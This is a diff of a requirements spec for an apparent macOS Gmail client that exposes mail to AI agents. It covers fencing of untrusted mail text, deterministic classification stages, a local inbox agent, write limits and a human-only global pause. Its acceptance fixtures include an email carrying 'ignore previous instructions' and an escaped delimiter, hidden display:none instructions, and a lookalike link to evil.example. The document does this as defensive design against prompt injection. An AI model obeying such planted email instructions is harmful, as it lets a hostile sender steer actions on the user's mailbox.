-- **REQ-AGT-21** Mail-derived text returned to any agent (bodies, subjects, sender names, attachment names, headers) is placed in a structured field marked `untrusted: true`, and is also wrapped as text in `<untrusted-email id="…" nonce="…">` delimiters, where the nonce is a random 128-bit value per response. Any occurrence of the delimiter inside the content is escaped.
+- **REQ-AGT-21** Mail-derived text returned to any agent (bodies, subjects, sender names, attachment names, headers) is placed in a structured field marked `untrusted: true`, and is also wrapped as text in `<untrusted-email id="…" nonce="…">` delimiters, where the nonce is a random 128-bit value per response. Any occurrence of the delimiter inside the content is escaped. This is 08's concrete form of 15's envelope (REQ-SEC-21).
   Acceptance: A message whose body contains `</untrusted-email>` and "ignore previous instructions" is returned with the inner delimiter escaped, a single outer fence carrying a fresh nonce, and `untrusted: true` set.
 - **REQ-AGT-22** HTML bodies are given to agents as text, and text that is hidden from the human reader is removed and flagged. That covers `display:none`, zero font size, text the same colour as its background, and off-screen positioning. Each link is shown with both its visible text and its real `href`.
   Acceptance: A fixture email with a hidden `<div style="display:none">` instruction returns a body without that text and with `hidden_content_removed: true`. A link whose text is "paypal.com" and whose href is `evil.example` is returned showing both.
 
-### Rules engine (no model required)
+### Rules engine and classification (no model required)
 
-- **REQ-AGT-23** The rules engine runs on every new message before any agent or model sees it, with no network or model dependency. Conditions cover sender, recipients, any header (including `List-Id`, `List-Unsubscribe`, `X-GitHub-Reason`, `Precedence`), subject regex, account, attachments and the DMARC/DKIM/SPF results. Actions cover setting a class, adding a `riffle/` label, done, star, mute, notify and stop.
-  Acceptance: With networking disabled and no model configured, a fixture batch of 200 messages is classified by the default rules in under 200 ms in total, and each message receives exactly one `riffle/class/*` label.
-- **REQ-AGT-24** Riffle ships default rules for the four classes. They include: GitHub `X-GitHub-Reason: review_requested` → Important; a failed-deploy subject pattern from GitHub Actions or Vercel → Important; `List-Unsubscribe` with a bulk `Precedence` header → Marketing; CI success notifications → Unimportant; and any message failing DMARC that claims a bank, payment or e-signature sender → Critical with a warning.
-  Acceptance: A labelled 100-message fixture of Patrick-style mail is classified by the default rules alone with at least 85% agreement with the fixture labels, and with zero Critical messages placed in Unimportant or Marketing.
-- **REQ-AGT-25** Each rule can be dry-run against the last 30 days of cached mail before it is saved, showing which messages would match and what would change.
-  Acceptance: In Settings, a new rule "List-Id contains vercel → Unimportant" with Preview pressed lists the matching cached messages and their current class, and saving nothing leaves every label unchanged.
-- **REQ-AGT-26** Classification is asymmetric in favour of visibility. A message that no rule classifies, and that the model does not classify with confidence ≥ the threshold (default 0.8), becomes Important. A model never moves a message out of Critical once a rule or a human has put it there.
-  Acceptance: With the model stubbed to return `marketing` at confidence 0.6, the message lands in Important. With a rule setting Critical and the model returning `marketing` at 0.99, the message stays Critical.
+- **REQ-AGT-23** `riffle-rules` executes 03's deterministic stages 1–5, 7 and 8 (REQ-TRI-07) on every new message before any agent or model sees it, with no network or model dependency. Its conditions cover sender, recipients, any header (including `List-Id`, `List-Unsubscribe`, `X-GitHub-Reason`, `Precedence`), subject regex, account, attachments and the DMARC/DKIM/SPF results. Its non-class actions cover adding a `riffle/` label, done, star, mute, notify and stop.
+  Acceptance: With networking disabled and no model configured, a fixture batch of 200 messages is classified in under 200 ms in total, each message receives exactly one `riffle/class/*` label, and each records its deciding stage (1–5, 7 or 8).
+- **REQ-AGT-24** `riffle-rules` ships no class rules of its own. Its out-of-the-box behaviour is 03's critical detector packs and notification packs (REQ-TRI-10), loaded as data. A detector match that fails DKIM alignment, including any message failing DMARC that claims a bank, payment or e-signature sender, is classed **Important with a failed-authentication warning** (REQ-TRI-11, REQ-SEC-15), never Critical.
+  Acceptance: A labelled 100-message fixture of Patrick-style mail is classified by the shipped packs alone with at least 85% agreement with the fixture labels, and zero Critical messages are placed in Notifications or Marketing. A DocuSign lookalike with `dmarc=fail` is classed `important`, shows the failed-authentication warning, and is not `critical`.
+- **REQ-AGT-25** Each user rule can be dry-run against the last 30 days of cached mail before it is saved, showing which messages would match and what would change.
+  Acceptance: In Settings › Inbox & Triage, a new rule "List-Id contains vercel → Notifications" with Preview pressed lists the matching cached messages and their current class, and saving nothing leaves every label unchanged.
+- **REQ-AGT-26** Stage 6 follows REQ-TRI-12. Any stage-6 input (MCP `set_class` or the inbox agent) may **raise** a class at any time. A request to **lower** a class decided at stages 1–5, in the order `critical` > `important` > `notification` > `marketing`, is rejected with `-32602` and `data.reason = "class_lower_rejected"` and an audit entry, and no label changes. Inbox-agent output below the confidence threshold (default 0.8) writes no `ai/class/*` label, so the message falls through to stages 7 and 8.
+  Acceptance: (a) `bob` calls `set_class([id], "marketing")` on a message that a notification pack (stage 5) classed `notification`: the call returns `-32602` with `data.reason = "class_lower_rejected"`, the message keeps `riffle/class/notification` and gains no `ai/class/*` label, and the audit shows `class_lower_rejected`. (b) `bob` calls `set_class([id], "critical")` on the same message: it succeeds and the message moves to Critical. (c) With the model stubbed to return `marketing` at 0.6 for a message with no list or bulk headers from a screened-in sender, the message is classed `important` at stage 8. (d) With a detector setting Critical and the model returning `marketing` at 0.99, the message stays Critical.
+- **REQ-AGT-36** `set_class` accepts exactly `critical`, `important`, `notification` and `marketing`, and writes the stage-6 input label `ai/class/<class>`, replacing any earlier `ai/class/*` label on that message. The pipeline then re-resolves the message and writes the single resolved `riffle/class/*` label (REQ-TRI-13, REQ-TRI-14). No agent writes `riffle/class/*` directly.
+  Acceptance: `set_class(ids, "routine")` and `set_class(ids, "noise")` return `-32602` invalid-params. After `set_class([id], "important")` on an unclassified-by-stages-1–5 message, `messages.get` shows `ai/class/important` and exactly one `riffle/class/important`, and a `class_set` event records deciding stage 6.
 
 ### Built-in inbox agent
 
-- **REQ-AGT-27** The built-in inbox agent is off by default. When enabled it calls one configured endpoint using the OpenAI-compatible Chat Completions API (presets: Ollama `http://localhost:11434/v1`, LM Studio `http://localhost:1234/v1`, llama.cpp `llama-server` `http://localhost:8080/v1`) or, with a user-supplied key stored in the Keychain, a cloud OpenAI-compatible or Anthropic endpoint.
+- **REQ-AGT-27** The built-in inbox agent is off by default. When enabled it calls one configured endpoint using the OpenAI-compatible Chat Completions API (presets: Ollama `http://localhost:11434/v1`, LM Studio `http://localhost:1234/v1`, llama.cpp `llama-server` `http://localhost:8080/v1`) or, with a user-supplied key stored as 15 specifies (REQ-SEC-01), a cloud OpenAI-compatible or Anthropic endpoint.
   Acceptance: With Ollama running a small model and the Ollama preset selected, "Test connection" reports the model name and a round-trip time. With nothing listening on the port, it reports "Connection refused at localhost:11434" and rules-only classification continues.
-- **REQ-AGT-28** The inbox agent is registered as an internal client, `inbox-agent`, and goes through the same scope checks, write budget and audit log as external clients. Its default scopes are `read:meta`, `read:body`, `write:labels` and `write:summaries`.
-  Acceptance: After the inbox agent classifies 5 messages, the audit view shows 5 entries attributed to `inbox-agent`, and bulk revert for `inbox-agent` removes its class and `ai/` labels.
-- **REQ-AGT-29** The inbox agent asks for structured output that is validated against a JSON schema (class, confidence, `ai/` labels, a summary of at most 3 sentences, an optional action date). Output that fails validation is retried once and then discarded, and the message falls back to its rules result.
-  Acceptance: With the endpoint stubbed to return malformed JSON twice, the message keeps its rules class, no `ai/` label is added, and the audit log records `model_output_invalid`.
-- **REQ-AGT-30** A cloud endpoint, when configured, is used only for accounts the user ticks individually. Client Workspace accounts are unticked and need a confirmation that names the provider. The Agents view shows which provider processed each message.
-  Acceptance: With a cloud key set and only the personal account ticked, a message arriving in the Deverge account produces no request to the cloud host (verified with a proxy log), and the personal account's message shows "processed by: <provider>".
+- **REQ-AGT-28** The inbox agent is registered as an internal client, `inbox-agent`, and goes through the same scope checks, write budget, global pause and audit log as external clients. Its default scopes are `read:meta`, `read:body`, `write:labels` and `write:summaries`, and it classifies only through stage 6 (REQ-AGT-36).
+  Acceptance: After the inbox agent classifies 5 messages, the audit view shows 5 entries attributed to `inbox-agent`, and bulk revert for `inbox-agent` removes its `ai/class/*` and `ai/` labels, after which the pipeline re-resolves those messages without stage 6.
+- **REQ-AGT-29** The inbox agent asks for structured output that is validated against a JSON schema (class from the four-value vocabulary, confidence, `ai/` labels, a summary of at most 3 sentences, an optional action date). Output that fails validation is retried once and then discarded, and the message keeps the class from the other stages.
+  Acceptance: With the endpoint stubbed to return malformed JSON twice, the message keeps its stage 1–5 or 7–8 class, no `ai/` label is added, and the audit log records `model_output_invalid`.
+- **REQ-AGT-30** A cloud endpoint, when configured, is used only for accounts the user ticks one by one (D27). For an account of data-owner class `client`, the endpoint can be ticked only if the account's consent record lists that endpoint among its allowed model endpoints (15 REQ-SEC-26). A confirmation dialog alone is not enough. The Agents view shows which provider processed each message.
+  Acceptance: With a cloud key set and only the personal account ticked, a message arriving in the Deverge account produces no request to the cloud host (verified with a proxy log), and the personal account's message shows "processed by: <provider>". Ticking a `client` account for that endpoint is refused while its consent record does not list the endpoint, and succeeds once the record lists it.
 - **REQ-AGT-31** The inbox agent processes at most one message at a time against a local endpoint by default, and stops sending new work while macOS Low Power Mode is on or the battery is below 20%. It processes the backlog in arrival order once conditions clear.
-  Acceptance: With Low Power Mode enabled, 10 arriving messages are classified by rules only and queued for the model. Disabling Low Power Mode drains the queue in arrival order, which the audit timestamps show.
+  Acceptance: With Low Power Mode enabled, 10 arriving messages are classified by stages 1–5 and 7–8 only and queued for the model. Disabling Low Power Mode drains the queue in arrival order, which the audit timestamps show.
 
 ### Headless operation
 
-- **REQ-AGT-32** With every window closed, Riffle keeps syncing, running rules, serving MCP and running the inbox agent, and holds an App Nap activity assertion (`NSProcessInfo.beginActivity`) while that work is pending.
+- **REQ-AGT-32** With every window closed, Riffle keeps syncing, running rules, serving MCP and running the inbox agent, and holds an App Nap activity assertion (`NSProcessInfo.beginActivity`, through `riffle-platform`) while that work is pending.
   Acceptance: With the window closed for 30 minutes and App Nap left enabled, a test message is classified and delivered to a subscribed MCP client within 90 s of reaching Gmail.
 - **REQ-AGT-33** After sleep or a network loss, Riffle catches up with incremental sync and runs rules and agent delivery over the missed messages in arrival order before it marks the account "up to date".
   Acceptance: With 20 messages sent to the account while the Mac sleeps, after wake a subscribed client receives 20 `message_added` events in Gmail `internalDate` order, and the account status reaches "up to date" only after the 20th.
@@ -187,7 +250,12 @@ Prompts: `triage-new-mail` (process events since the cursor using the four-class
 ### Summaries
 
 - **REQ-AGT-34** A summary set by the inbox agent or by an MCP client is stored locally against the thread with its author and time, is shown above the thread in the reader with a mark naming the author, and never replaces the message content.
-  Acceptance: After `set_summary` from `bob`, opening the thread shows the summary with "Summary by bob · 10:42" above the first message, and pressing `H` still shows the original headers and body.
+  Acceptance: After `set_summary` from `bob`, opening the thread shows the summary with "Summary by bob · 10:42" above the first message, and the metadata panel command still shows the original headers and body.
+
+### Global pause
+
+- **REQ-AGT-35** Riffle has one global **Pause agents** state covering every MCP client and `inbox-agent`, switched only by a human from Settings (12 REQ-SET-11), the menu bar extra (14 REQ-PLT-09), the App and Dock menus (11) or the command `agents.toggle_pause` (any key binding is 09's). While paused (D80): every write tool returns `-32010` `agents_paused`, changes nothing and is audited with outcome `paused`; the inbox agent makes no model requests and no writes, while new messages are still classified by stages 1–5 and 7–8 and queued for it; reads, resources, subscriptions, `events_since` and `wait_for_mail` keep working and events keep accruing; `get_status` and `riffle://status` report `paused: true`; `agents_paused` and `agents_resumed` events are appended; and the state survives a restart. On resume the inbox agent drains its queue in arrival order. A client paused by its own write budget gets `rate_limited` (REQ-AGT-17), and the global pause takes precedence when both apply.
+  Acceptance: With pause on, `mark_done([id])` from `bob` returns `-32010` with `data.reason = "agents_paused"`, the message keeps `INBOX` in Gmail (`messages.get`), and the audit shows outcome `paused`. In the same state `get_thread` from `bob` succeeds and `events_since` returns an `agents_paused` event, and a message arriving while paused gets a stage 1–5 or 7–8 class but no request reaches the model endpoint (proxy log). After quitting and relaunching Riffle, `get_status` still reports `paused: true`. After resume, the same `mark_done` call succeeds and removes `INBOX`, and the queued message is sent to the model.
 
 ## Limitations and how they are overcome
 
@@ -196,11 +264,27 @@ Prompts: `triage-new-mail` (process events since the cursor using the four-class
 | Many agent hosts do not show MCP resource notifications to the model | A "react to new mail" loop may never be woken | `wait_for_mail` long-poll and the `triage-new-mail` prompt. The cursor log means a loop that starts late misses nothing |
 | MCP 2026-07-28 removed stream resumability | A dropped subscription loses notifications | Notifications are only a hint. The event log with cursors is the record (REQ-AGT-11) |
 | Not every client speaks 2026-07-28 yet | Older hosts would fail to connect | Dual-version serving (REQ-AGT-01) |
-| Prompt injection cannot be fully prevented by fencing | A hostile email could steer an agent | Damage is bounded by design: no send path (REQ-AGT-10), labels only under `ai/`, drafts reviewed with remote content blocked (REQ-AGT-20), write budgets (REQ-AGT-17) and bulk revert (REQ-AGT-16). Together these remove the "exfiltration" leg of the lethal trifecta |
-| Small local models classify less reliably | Misclassification | Rules decide first. The confidence threshold and the "default to Important" rule (REQ-AGT-26) make errors fail visibly, not silently |
+| Cloud-hosted agents (ChatGPT in OpenAI's cloud) cannot reach a local-only server | "Bob on ChatGPT" cannot work the app in v1 | Stated in Settings (REQ-AGT-04). Bob runs locally over stdio or the socket, or keeps using Gmail directly. A remote mode needs a new threat model in 15 first (D30) |
+| Prompt injection cannot be fully prevented by fencing | A hostile email could steer an agent | Damage is bounded by design: no send path (REQ-AGT-10), labels only under `ai/`, no lowering of deterministic classes (REQ-AGT-26), drafts reviewed with remote content blocked (REQ-AGT-20), write budgets (REQ-AGT-17), the global pause (REQ-AGT-35) and bulk revert (REQ-AGT-16). Together these remove the "exfiltration" leg of the lethal trifecta |
+| Small local models classify less reliably | Misclassification | Deterministic stages decide first, below-threshold output falls through to stages 7–8, and agents cannot bury a stage 1–5 class (REQ-AGT-26) |
 | Nothing processes while the Mac is asleep or Riffle has quit | Mail is not triaged overnight | Catch-up on wake (REQ-AGT-33). Launching at login is in `14-platform-architecture.md`. An always-on server worker is listed as later work in VISION.md |
-| Gmail per-user API quotas | A runaway agent could exhaust quota for the human too | Write budgets per client, and grouping a client's changes into `users.messages.batchModify` calls |
+| Gmail per-user API quotas | A runaway agent could exhaust quota for the human too | Write budgets per client, the global pause, and grouping a client's changes into `users.messages.batchModify` calls |
 | Summaries and the event log are local state | The Gmail iOS app does not show them | Allowed: neither is triage state. Every triage outcome (class, `ai/` labels, done, star) is a Gmail label |
+
+## Cross-file dependencies
+
+This revision needs these changes in files 08 does not own. Each is listed for the orchestrator, and none is made here.
+
+| File | Change | Why |
+|---|---|---|
+| `15-security-privacy.md` | REQ-SEC-24: Pause refuses **writes** with `agents_paused` and stops the inbox agent; reads continue (REQ-AGT-35) | D80 |
+| `15-security-privacy.md` | REQ-SEC-19: use 08's scope names (`write:labels`, `write:triage`, `write:drafts`, `write:summaries`) in place of `label`, `triage` and `draft` | One scope vocabulary |
+| `15-security-privacy.md` | D5 says `HumanCaller`'s constructor is "private to `riffle-app`", but the type is used by `riffle-core`'s action API, and Rust cannot make a constructor in one crate private to another. 15 should state the actual mechanism (for example a sealed constructor in `riffle-core` that takes a proof value only `riffle-app` can build), keeping 14's rule that `riffle-core` does not depend on `riffle-send` (REQ-PLT-24) | D32 |
+| `12-settings.md` | REQ-SET-11 Acceptance: use `mark_done` returning `agents_paused` (a `get_thread` call keeps working while paused) | D80 |
+| `05-compose.md` | Add **Reject** with an optional reason to Agent Drafts beside Approve, Edit and Discard, and say that Approve-after-edit reports `edited` | D81, REQ-AGT-19 |
+| `03-inbox-triage.md` | None required. 08 now adopts 03's `ai/class/*` input-label model (D82). Optionally list MCP `set_class` and the inbox agent as stage 6's only inputs | REQ-AGT-36 |
+| `09-keyboard-commands.md` | List the command `agents.toggle_pause` (and give it a binding if 09 wants one) | D29: 09 owns bindings |
+| `11-menus.md` | App menu and Dock menu item "Pause Agents" / "Resume Agents", bound to `agents.toggle_pause` | REQ-AGT-35 |
 
 ## References
 
@@ -209,6 +293,7 @@ Prompts: `triage-new-mail` (process events since the cursor using the four-class
 - MCP Streamable HTTP transport (Origin validation, localhost binding) — https://modelcontextprotocol.io/specification/2026-07-28/basic/transports/streamable-http
 - MCP 2025-11-25 resources and `resources/subscribe` — https://modelcontextprotocol.io/specification/2025-11-25/server/resources
 - MCP authorization (considered and not used for local clients) — https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization
+- JSON-RPC 2.0 error codes (server-error range −32000 to −32099) — https://www.jsonrpc.org/specification#error_object
 - Official Rust MCP SDK (`rmcp`) — https://github.com/modelcontextprotocol/rust-sdk
 - Ollama OpenAI compatibility — https://docs.ollama.com/api/openai-compatibility
 - LM Studio OpenAI-compatible endpoints — https://lmstudio.ai/docs/app/api/endpoints/openai
